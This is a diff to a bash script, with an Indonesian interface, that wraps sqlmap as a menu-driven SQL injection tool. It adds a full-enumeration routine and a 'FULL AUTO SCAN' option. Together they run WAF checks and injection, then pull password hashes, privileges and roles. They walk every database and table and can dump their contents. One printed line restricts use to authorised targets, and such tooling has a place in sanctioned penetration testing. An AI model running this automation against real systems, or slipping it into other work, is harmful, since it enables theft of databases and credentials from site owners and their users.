@@ -514,7 +514,68 @@ EOF
 
 # ─────────────────────────────────────────────────────────────────────────────
 #  MENU 2: SQL INJECTION & ENUMERATION
-# ─────────────────────────────────────────────────────────────────────────────
+# -----------------------------------------------------------------------------
+#  FULL ENUMERATION & FULL AUTO SCAN
+# -----------------------------------------------------------------------------
+# Capture sqlmap stdout safely (array args, no word-splitting).
+_sqlmap_capture() {
+  sqlmap --batch "${SQLMAP_ARGS[@]}" "$@" 2>/dev/null
+}
+
+full_enumeration() {
+  local with_dump="$1"
+  echo -e "\n  ${INFO} ${C}Full enumeration dimulai...${N}"
+  run_sqlmap --banner --current-user --current-db --is-dba --hostname
+  run_sqlmap --dbs
+  run_sqlmap --passwords --privileges --roles
+
+  local dbs db tbls tbl
+  dbs="$(_sqlmap_capture --dbs | sed -n 's/^\[\*\] \([A-Za-z0-9_]*\)$/\1/p' | grep -vE '^(information_schema|mysql|performance_schema|sys|master|model|msdb|tempdb)$' | sort -u)"
+  if [[ -z "$dbs" ]]; then
+    echo -e "  ${WARN} Tidak bisa auto-parse daftar DB; gunakan Enumerate Tables manual."
+    return 0
+  fi
+  for db in $dbs; do
+    echo -e "\n  ${INFO} ${Y}DB:${N} ${G}$db${N}"
+    run_sqlmap -D "$db" --tables
+    tbls="$(_sqlmap_capture -D "$db" --tables | sed -n 's/^| \(.*\) |$/\1/p' | tr -d ' ' | grep -v '^$' | grep -v '^Table$' | sort -u)"
+    for tbl in $tbls; do
+      [[ -z "$tbl" ]] && continue
+      echo -e "    ${INFO} ${C}$db.$tbl${N}"
+      run_sqlmap -D "$db" -T "$tbl" --columns
+      if [[ "$with_dump" == "dump" ]]; then
+        run_sqlmap -D "$db" -T "$tbl" --dump --threads="$THREADS"
+      fi
+    done
+  done
+  echo -e "\n  ${OK} Full enumeration selesai."
+}
+
+full_autoscan() {
+  banner "FULL AUTO SCAN - recon to dump"
+  echo -e "  ${WARN} Ini akan menjalankan: WAF check, basic scan, enumeration, lalu dump.${N}"
+  echo -e "  ${WARN} Hanya untuk target dengan izin tertulis (RoE).${N}\n"
+  local go_dump="nodump"
+  if yes_no "  Termasuk dump data (bisa sangat lama)?" N; then go_dump="dump"; fi
+  confirm "  Ketik 'FULLSCAN' untuk mulai" "FULLSCAN" || return 0
+
+  echo -e "\n  ${C}[1/4]${N} WAF & basic checks..."
+  command -v wafw00f >/dev/null 2>&1 && wafw00f "$TARGET_URL" 2>/dev/null | tail -n 3 || true
+  run_sqlmap --check-waf || true
+
+  echo -e "\n  ${C}[2/4]${N} Basic injection scan..."
+  run_sqlmap --smart
+
+  echo -e "\n  ${C}[3/4]${N} Enumerating databases & tables..."
+  full_enumeration "$go_dump"
+
+  echo -e "\n  ${C}[4/4]${N} Selesai."
+  if [[ "$go_dump" == "dump" ]]; then
+    echo -e "  ${OK} Data tersimpan di: ${G}${DUMP_DIR:-$OUTPUT_DIR}${N}"
+  else
+    echo -e "  ${OK} Enumerasi selesai (tanpa dump)."
+  fi
+}
 menu_sqli() {
   while :; do
     banner "MODUL 2: SQL INJECTION & ENUMERATION"
@@ -527,6 +588,7 @@ menu_sqli() {
   ${C}5)${N} Tamper / WAF Bypass   ${D}(--tamper presets)${N}
   ${C}6)${N} Forms Detection       ${D}(--forms)${N}
   ${C}7)${N} Crawl Website         ${D}(--crawl=2)${N}
+  ${C}8)${N} Full Enumeration      ${D}(all DBs -> tables -> columns)${N}
   ${C}k)${N} Kembali
 EOF
     hr
@@ -575,6 +637,7 @@ EOF
         local depth; depth="$(ask_int 'Crawl depth' 2 1 5)"
         run_sqlmap --crawl="$depth" --forms
         ;;
+      8) full_enumeration nodump ;;
       k|K) return ;;
       *) echo -e "  ${ERR} Pilihan tidak valid." ;;
     esac
@@ -913,6 +976,7 @@ main_menu() {
   ${C}5)${N} Advanced & Evasion         ${D}(proxy/tor/auth/tamper)${N}
   ${C}6)${N} Reports & Logs
   ${C}7)${N} Utilities
+  ${C}8)${N} ${R}FULL AUTO SCAN${N}          ${D}(recon -> inject -> enum -> dump)${N}
   ${D}─────────────────────────────────────────────────────${N}
   ${C}!${N} Exit
 EOF
@@ -928,6 +992,7 @@ EOF
       5) menu_advanced ;;
       6) menu_reports ;;
       7) menu_utils ;;
+      8) full_autoscan ;;
       "!"|q|Q|quit|exit)
         shutdown_animation; log INFO "exit"; exit 0 ;;
       *) echo -e "  ${ERR} Pilihan tidak valid." ; sleep 1 ;;
